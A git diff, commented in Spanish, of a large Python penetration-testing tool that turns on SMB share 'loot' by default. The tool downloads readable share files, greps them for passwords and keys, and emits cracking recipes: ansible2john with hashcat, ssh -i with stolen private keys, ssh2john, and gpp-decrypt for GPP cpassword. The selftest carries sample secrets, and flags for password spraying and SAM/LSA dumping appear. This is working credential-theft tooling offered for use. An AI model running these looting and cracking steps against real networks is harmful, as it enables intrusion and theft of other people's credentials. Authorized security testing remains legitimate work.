@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.22.0"
+__version__ = "2.23.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -3858,33 +3858,45 @@ def _loot_eligible(files, cap):
     return eligible[:_LOOT_MAX_FILES], skipped_big, skipped_fp
 
 
-def _loot_file_steps(rel, local, text, hits):
-    """Next-steps que explotan ESTE fichero de botín: cat + líneas que casaron, pista por tipo de
-    fichero (nombre) y recetas de cracking para los tipos de alto valor (vault/clave/GPP). Devuelve
-    (lista_de_pasos, etiquetas_destacadas). Puro → testeable sin red."""
-    q = shlex.quote(str(local))
-    steps = [f"cat {q}   # fichero descargado — líneas que casaron:"]
-    steps += [f"  [{label}] {line}" for label, line in hits]
-    tags = sorted({label for label, _ in hits})
-    hint = _loot_hivalue_hint(rel)
-    if hint:
-        steps.append(f"# {hint}")
-    low = (text or "")
+def _loot_value_summary(hits, limit=3):
+    """Resumen legible de los secretos de un fichero para el TEXTO del hallazgo (NO comandos):
+    hasta `limit` líneas distintas que casaron, cada una recortada. Esto es lo que el operador
+    quiere LEER (el valor en sí), y por eso va en el texto del hallazgo, no en un bloque de
+    comandos. Puro → testeable sin red."""
+    vals, seen = [], set()
+    for _label, line in hits:
+        v = " ".join((line or "").split())[:120]        # colapsa espacios, recorta
+        if v and v not in seen:
+            seen.add(v)
+            vals.append(v)
+        if len(vals) >= limit:
+            break
+    return vals
+
+
+def _loot_crack_cmds(rel, text):
+    """SOLO comandos REALES que convierten este fichero en una credencial usable (vault/clave
+    privada/GPP). NUNCA incluye las líneas de secreto ni comentarios sueltos como si fueran
+    comandos — ese era el bug que ensuciaba el informe. Devuelve (comandos, etiquetas_crack).
+    La pista por tipo de fichero de alto valor va aparte, en el TEXTO del hallazgo, no aquí.
+    Puro → testeable sin red."""
+    cmds, tags = [], []
+    low = text or ""
     if "$ANSIBLE_VAULT" in low:
         tags.append("vault Ansible")
-        steps += [
-            f"ansible2john {q} > vault.hash   # extrae el hash del $ANSIBLE_VAULT",
-            "hashcat -m 16900 vault.hash /usr/share/wordlists/rockyou.txt   # crackéalo → contraseña del vault",
-            "ansible-vault decrypt <fichero>   # con esa contraseña, descifra el valor real"]
+        cmds += [
+            "ansible2john vault.txt > vault.hash   # pega el bloque $ANSIBLE_VAULT en vault.txt",
+            "hashcat -m 16900 vault.hash /usr/share/wordlists/rockyou.txt   # → contraseña del vault",
+            "ansible-vault decrypt vault.txt   # con esa contraseña, descifra el valor real"]
     if re.search(r"-----BEGIN (?:RSA |DSA |EC |OPENSSH |PGP |ENCRYPTED )?PRIVATE KEY", low):
         tags.append("clave privada")
-        steps += [
-            f"chmod 600 {q}; ssh -i {q} usuario@host   # úsala para autenticar",
-            f"ssh2john {q} > key.hash && hashcat -m 22921 key.hash /usr/share/wordlists/rockyou.txt   # si pide passphrase"]
+        cmds += [
+            "chmod 600 id_rsa; ssh -i id_rsa usuario@host   # úsala para autenticar",
+            "ssh2john id_rsa > key.hash && hashcat -m 22921 key.hash /usr/share/wordlists/rockyou.txt   # si pide passphrase"]
     if re.search(r"cpassword\s*=\s*[\"']?[A-Za-z0-9+/=]{4,}", low):
         tags.append("GPP cpassword")
-        steps.append("gpp-decrypt <cpassword>   # contraseña en claro de la cuenta del GPO (clave AES pública de MS)")
-    return steps, sorted(set(tags))
+        cmds.append("gpp-decrypt <cpassword>   # contraseña en claro de la cuenta del GPO (clave AES pública de MS)")
+    return cmds, tags
 
 
 def _smbclient_auth(user, secret="", is_hash=False, domain=""):
@@ -3940,7 +3952,10 @@ def _loot_share(res, ip, share, auth, base, cred_label=""):
     if gets:
         run_capture(["smbclient", f"//{ip}/{share}"] + auth + ["-c", "prompt OFF; " + "; ".join(gets)], timeout=600)
     # Grep LOCAL de lo descargado (+ marca por nombre los binarios de alto valor).
-    looted, with_hits = 0, 0
+    # El VALOR del secreto va en el TEXTO del hallazgo (lo que el operador quiere leer); al bloque
+    # de comandos solo van recetas REALES de cracking (vault/clave/GPP). La evidencia línea-a-línea
+    # va a un _step (visible en el HTML), nunca como comando.
+    looted, with_hits, evidence = 0, 0, []
     for rel, local, _sz in local_map:
         try:
             data = local.read_bytes()
@@ -3948,26 +3963,40 @@ def _loot_share(res, ip, share, auth, base, cred_label=""):
             continue
         looted += 1
         is_hivalue = bool(_LOOT_HIVALUE_NAME_RE.search(rel))
+        local_rel = f"loot/{_fs_safe(share)}/" + rel.replace("\\", "/")
         if _is_probably_binary(data[:4096]):
             if is_hivalue:                              # binario de oro (.kdbx/.pfx/…): grep no lo ve → márcalo por nombre
                 with_hits += 1
-                _bf = f"SMB loot{tag} '{share}': {rel} — fichero de alto valor (binario)"
+                hint = _loot_hivalue_hint(rel)
+                _bf = (f"Botín{tag} '{share}': {rel} — fichero de alto valor (binario)" +
+                       (f" · {hint}" if hint else " · revísalo: puede contener credenciales/claves"))[:400]
                 res["findings"].append(("alta", _bf))
-                _attach_cmd(res, _bf, [f"file {shlex.quote(str(local))}   # fichero de alto valor descargado",
-                                       f"# {_loot_hivalue_hint(rel) or 'revísalo: puede contener credenciales/claves'}"])
+                evidence.append(f"{local_rel}  (binario de alto valor)")
             continue
         text = data.decode("utf-8", errors="replace")
         hits = _loot_grep(text)
         if not hits and not is_hivalue:
             continue
         with_hits += 1
-        steps, tags = _loot_file_steps(rel, local, text, hits)
-        _lh = (f"SMB loot{tag} '{share}': {rel} — " +
-               (", ".join(tags) if tags else f"{len(hits)} línea(s) con posible secreto"))
+        cmds, crack_tags = _loot_crack_cmds(rel, text)
+        tags = sorted(set([lbl for lbl, _ in hits] + crack_tags))
+        vals = _loot_value_summary(hits)
+        hint = _loot_hivalue_hint(rel) if (is_hivalue and not hits) else ""
+        _lh = (f"Botín{tag} '{share}': {rel} — " +
+               (", ".join(tags) if tags else ("posible secreto" if not hint else hint)))
+        if vals:
+            _lh += ": " + " · ".join(vals)
+        elif hint:
+            _lh += f" · {hint}"
+        _lh = _lh[:400]
         res["findings"].append(("alta", _lh))
-        _attach_cmd(res, _lh, steps)
+        if cmds:                                        # SOLO si hay receta real de cracking
+            _attach_cmd(res, _lh, cmds)
+        evidence.append(f"{local_rel}:")
+        evidence += [f"  [{lbl}] {ln}" for lbl, ln in hits]
     _step(res, f"smbclient //{ip}/{share} … get (x{len(gets)})",
-          looted > 0, "\n".join(f"{rel}  ({sz}B)" for rel, _l, sz in local_map[:50]),
+          looted > 0,
+          "\n".join(evidence[:200]) if evidence else "\n".join(f"{rel}  ({sz}B)" for rel, _l, sz in local_map[:50]),
           note=f"--loot: {looted} fichero(s) ≤ {LOOT_MAX_MB} MB descargados de '{share}' a {loot_root} "
                f"({with_hits} con coincidencia; {skipped_big} por encima del cap; {skipped_fp} ruido de instalador)")
 
@@ -4278,16 +4307,20 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 _attach_cmd(res, _dep_f, _dep_cmds)
             for share in shares[:5]:
                 _smb_spider(res, ip, share, spider_user or "")
-            # --loot: DESCARGA (solo lectura) los ficheros bajo el cap de tamaño de CADA share
-            # legible y hace grep LOCAL de su contenido (+ marca binarios de alto valor por nombre).
-            # Independiente de --spider: lee DENTRO de los ficheros, no solo sus nombres.
-            if LOOT:
+            # BOTÍN (por defecto): DESCARGA (solo lectura) los ficheros bajo el cap de tamaño de
+            # CADA share legible y hace grep LOCAL de su CONTENIDO (+ marca binarios de alto valor
+            # por nombre). Lee DENTRO de los ficheros, no solo sus nombres. Va a su propia sección
+            # del informe ("🗂️ Botín de shares SMB") para no mezclarse con el ruido de SMB.
+            if LOOT and shares:
                 _loot_auth = _smbclient_auth(spider_user or "")
+                _loot_fp = _fp("smb-loot", "🗂️ Botín de shares SMB (contenido descargado, solo lectura)", res["ports"])
                 for share in shares:
-                    _loot_share(res, ip, share, _loot_auth, base)
-            # --spider: además del spider por NOMBRE (smbclient, arriba), spidering de
-            # CONTENIDO con nxc (grep dentro de los ficheros) con la identidad que abrió sesión.
-            if SPIDER and shares:
+                    _loot_share(_loot_fp, ip, share, _loot_auth, base)
+                if _loot_fp["findings"]:
+                    res["_loot_fp"] = _loot_fp
+            # nxc content-spider: SOLO con --no-loot. Si el botín está activo (por defecto) ya lee
+            # dentro de los ficheros, así que el spider de contenido de nxc sería ruido duplicado.
+            elif SPIDER and shares:
                 su = spider_user or ""
                 _nxc_spider(res, nxc, ip, ["-u", su, "-p", ""], f"-u {shlex.quote(su)} -p ''",
                             shares, SPIDER_PATTERN)
@@ -10222,7 +10255,10 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
             if proto == "ftp":
                 out.append(fp_ftp(ip, ports, services, host, deep))
             elif proto == "smb":
-                out.append(fp_smb(ip, ports, services, host, deep, base=base))
+                _smbfp = fp_smb(ip, ports, services, host, deep, base=base)
+                out.append(_smbfp)
+                if _smbfp.get("_loot_fp"):              # botín de shares → su propia sección del informe
+                    out.append(_smbfp.pop("_loot_fp"))
             elif proto == "nfs":
                 out.append(fp_nfs(ip, ports, services, host, deep))
             elif proto == "dns":
@@ -14135,15 +14171,16 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 res["findings"].append(("info",
                     f"SMB (cred {u}): {len(logged)} usuario(s) con sesión activa en el objetivo — "
                     + ", ".join(logged[:10]) + (" …" if len(logged) > 10 else "")))
-            if SPIDER and readable:
-                _nxc_spider(res, nxc, ip, A(), shown_auth, readable, SPIDER_PATTERN)
-            # --loot CON la credencial: descarga+grep local del contenido de cada share legible
-            # (los shares post-foothold suelen esconder el mejor botín). smbclient con la misma
-            # identidad que nxc validó (hash → --pw-nt-hash).
+            # BOTÍN (por defecto) CON la credencial: descarga+grep local del contenido de cada
+            # share legible (los shares post-foothold suelen esconder el mejor botín). smbclient
+            # con la misma identidad que nxc validó (hash → --pw-nt-hash).
             if LOOT and readable:
                 _loot_auth = _smbclient_auth(u, secret, is_hash, domain)
                 for share in readable:
                     _loot_share(res, ip, share, _loot_auth, base, cred_label=u)
+            # nxc content-spider: SOLO con --no-loot (si no, el botín ya lee dentro → duplicado).
+            elif SPIDER and readable:
+                _nxc_spider(res, nxc, ip, A(), shown_auth, readable, SPIDER_PATTERN)
             # GPP (Group Policy Preferences) cpassword en SYSVOL — SOLO en un DC (SYSVOL no
             # existe en un SMB/Samba suelto). Fallo de higiene clásico (MS14-025): hasta 2014
             # Windows dejaba empujar contraseñas por GPO cifradas en XML dentro de SYSVOL con
@@ -20103,16 +20140,25 @@ def selftest():
     assert _LOOT_HIVALUE_NAME_RE.search("Backups\\secrets.kdbx") and _LOOT_HIVALUE_NAME_RE.search("id_rsa")
     assert _LOOT_HIVALUE_NAME_RE.search("inetpub\\app\\web.config")
     assert not _LOOT_HIVALUE_NAME_RE.search("notes.txt")
-    # _loot_file_steps: receta por tipo (vault→ansible2john/16900, clave→ssh -i, GPP→gpp-decrypt).
-    _vtxt = "pwm_admin_login: svc\n$ANSIBLE_VAULT;1.1;AES256\n"
-    _vs, _vt = _loot_file_steps("Ansible\\defaults\\main.yml", Path("/tmp/x/main.yml"), _vtxt, _loot_grep(_vtxt))
-    assert "vault Ansible" in _vt and any("ansible2john" in s for s in _vs) and any("16900" in s for s in _vs)
-    _ks, _kt = _loot_file_steps("id_rsa", Path("/tmp/x/id_rsa"),
-                                "-----BEGIN OPENSSH PRIVATE KEY-----\n", [("clave privada", "-----BEGIN OPENSSH PRIVATE KEY-----")])
-    assert "clave privada" in _kt and any("ssh -i" in s for s in _ks)
-    _gtxt = 'cpassword="edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh"\n'
-    _gs, _gt = _loot_file_steps("Groups.xml", Path("/tmp/x/Groups.xml"), _gtxt, _loot_grep(_gtxt))
-    assert "GPP cpassword" in _gt and any("gpp-decrypt" in s for s in _gs)
+    # _loot_value_summary: el VALOR del secreto va al TEXTO del hallazgo (lo que se LEE), deduplicado,
+    # con espacios colapsados y recortado. (Antes esto se colaba al bloque de comandos → bug del informe.)
+    _vals = _loot_value_summary([("asignación de secreto", "ansible_password: Welcome1"),
+                                 ("asignación de secreto", "ansible_password: Welcome1"),   # dup → 1 sola vez
+                                 ("asignación de secreto", '  <user   username="admin"  password="T0mc@tAdm1n" />')])
+    assert _vals == ["ansible_password: Welcome1", '<user username="admin" password="T0mc@tAdm1n" />']
+    # _loot_crack_cmds: SOLO recetas REALES (vault→ansible2john/16900, clave→ssh -i, GPP→gpp-decrypt).
+    # NUNCA incluye las líneas de secreto ni comentarios sueltos como si fueran comandos (el bug).
+    _vc, _vt = _loot_crack_cmds("Ansible\\defaults\\main.yml", "pwm_admin_login: svc\n$ANSIBLE_VAULT;1.1;AES256\n")
+    assert "vault Ansible" in _vt and any("ansible2john" in c for c in _vc) and any("16900" in c for c in _vc)
+    assert not any(c.lstrip().startswith(("#", "[", "cat ")) for c in _vc)       # sin pseudo-comandos
+    _kc, _kt = _loot_crack_cmds("id_rsa", "-----BEGIN OPENSSH PRIVATE KEY-----\n")
+    assert "clave privada" in _kt and any("ssh -i" in c for c in _kc)
+    _gc, _gt = _loot_crack_cmds("Groups.xml", 'cpassword="edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh"\n')
+    assert "GPP cpassword" in _gt and any("gpp-decrypt" in c for c in _gc)
+    # texto plano con un secreto PERO sin vault/clave/GPP → 0 comandos (el valor va en el texto, no hay
+    # receta de cracking que ofrecer): así el informe no inventa comandos donde no los hay.
+    _plc, _plt = _loot_crack_cmds("inventory", "ansible_password: Welcome1\n")
+    assert _plc == [] and _plt == []
 
     # fp_msrpc: si rpcdump.py revela MS-RPRN/MS-PAR (spooler expuesto), ahora es un hallazgo
     # 'alta' (antes quedaba enterrado en el output crudo + sugerencia genérica de grep) y el
@@ -28699,21 +28745,26 @@ def main():
                          "válida en local). En un Windows SUELTO (sin dominio) no hace falta: sin dominio, nxc "
                          "ya valida contra la SAM local por defecto. También se aplica al volcado automático "
                          "de SAM/LSA que dispara un (Pwn3d!) por SMB.")
+    g_spider.add_argument("--no-loot", action="store_true",
+                    help="Desactiva el BOTÍN de shares SMB, que va ACTIVO por defecto: NO descargar ni "
+                         "greppear el contenido de los shares legibles. Úsalo si solo quieres recon rápido "
+                         "o no quieres el tráfico/disco de las descargas. (Con --no-loot puedes activar el "
+                         "antiguo spider de contenido vía nxc con --spider.)")
+    g_spider.add_argument("--loot", nargs="?", type=float, const=2.0, default=None, metavar="MB",
+                    help="Cambia el cap de tamaño POR FICHERO del botín, en MB. El botín ya va ACTIVO por "
+                         "defecto a 2 MB: NO hace falta --loot para activarlo. '--loot 10' sube el cap a "
+                         "10 MB, '--loot 0.5' lo baja a 512 KB. (El botín descarga —solo lectura— los "
+                         "ficheros ≤ cap de cada share legible a <salida>/loot/ y grepea su CONTENIDO: "
+                         "contraseñas, claves privadas, vault de Ansible… Para apagarlo: --no-loot.)")
     g_spider.add_argument("--spider", action="store_true",
-                    help="SMB: spidering de CONTENIDO de los shares legibles con nxc (--spider SHARE "
-                         "--content): busca secretos DENTRO de los ficheros, no solo por el nombre. Usa la "
-                         "credencial aportada (-u/-p/-H) si la das, o la sesión anónima que haya entrado. "
-                         "Lento en shares grandes — opt-in. Ver --pattern para afinar la búsqueda.")
+                    help="(Avanzado — requiere --no-loot) Spider de CONTENIDO de los shares legibles con nxc "
+                         "(--spider SHARE --content). El botín por defecto ya lee dentro de los ficheros y "
+                         "con más detalle; este flag es el método ANTIGUO, por si quieres específicamente la "
+                         "salida de nxc. Sin efecto si el botín está activo (se ignora con un aviso).")
     g_spider.add_argument("--pattern", metavar="PATRON",
                     help="Patrón(es) para --spider (nxc --pattern), separados por coma. Si no lo das, "
                          "--spider busca un regex de secretos por defecto (passw/secret/cred/claves). "
-                         "Dar --pattern implica --spider.")
-    g_spider.add_argument("--loot", nargs="?", type=float, const=2.0, default=None, metavar="MB",
-                    help="SMB: DESCARGA (solo lectura) los ficheros bajo un cap de tamaño de los shares "
-                         "legibles a <salida>/loot/ y hace grep LOCAL de su CONTENIDO en busca de secretos "
-                         "(contraseñas, claves privadas, vault de Ansible…) — lee DENTRO de cada fichero, no "
-                         "solo por nombre. Cap por fichero en MB: '--loot' solo = 2 MB, '--loot 10' = 10 MB. "
-                         "Opt-in (más tráfico/disco).")
+                         "Dar --pattern implica --spider (y, como --spider, requiere --no-loot).")
     g_creds.add_argument("--hide-secrets", "--hide-passwords", dest="hide_secrets", action="store_true",
                     help="Enmascara con '***' la contraseña/hash REAL que aportaste en las vistas previas "
                          "de comando del informe. Por defecto se MUESTRA en claro (para copiar-pegar "
@@ -28839,9 +28890,13 @@ def main():
     NUCLEI = args.nuclei
     SPIDER = args.spider or bool(args.pattern)   # --pattern implica --spider
     SPIDER_PATTERN = [s.strip() for s in args.pattern.split(",") if s.strip()] if args.pattern else None
-    LOOT = args.loot is not None            # '--loot' (con o sin número) activa; ausente = off
+    LOOT = not args.no_loot                  # BOTÍN activo por defecto; --no-loot lo apaga
     if args.loot is not None and args.loot > 0:
-        LOOT_MAX_MB = args.loot             # '--loot 10' → 10 MB; '--loot' solo → const 2.0
+        LOOT_MAX_MB = args.loot              # '--loot 10' → 10 MB; '--loot 0.5' → 512 KB (solo cambia el cap)
+    if SPIDER and LOOT:                       # --spider es el método antiguo; el botín lo sustituye
+        print("[*] --spider/--pattern se ignoran: el botín de shares (activo por defecto) ya lee el "
+              "contenido de los ficheros. Usa --no-loot si quieres el spider de contenido de nxc.",
+              file=sys.stderr)
     USERENUM_WORDLIST = args.userenum_wordlist
     NO_USERENUM = args.no_userenum
     SPRAY_PASSWORDS = [p for p in (args.spray.split(",") if args.spray else []) if p] or None
